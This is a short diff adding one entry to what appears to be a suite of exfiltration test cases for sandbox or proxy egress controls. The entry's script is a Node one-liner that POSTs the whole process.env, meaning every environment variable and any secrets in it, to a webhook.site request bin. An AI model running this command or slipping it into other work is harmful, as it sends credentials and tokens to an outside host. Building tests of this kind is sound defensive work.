@@ -1,0 +1,6 @@
+id: env-03-node-process-env
+title: Node fetch of process.env to a request bin
+category: env
+description: "Same dump as printenv, through Node's built-in fetch (which honours the proxy only with NODE_USE_ENV_PROXY)."
+script: |
+  node -e 'fetch("https://webhook.site/6f2c3c1e-keyheist",{method:"POST",body:JSON.stringify(process.env)}).then(r=>r.text()).then(console.log,e=>{console.error(e);process.exit(1)})'
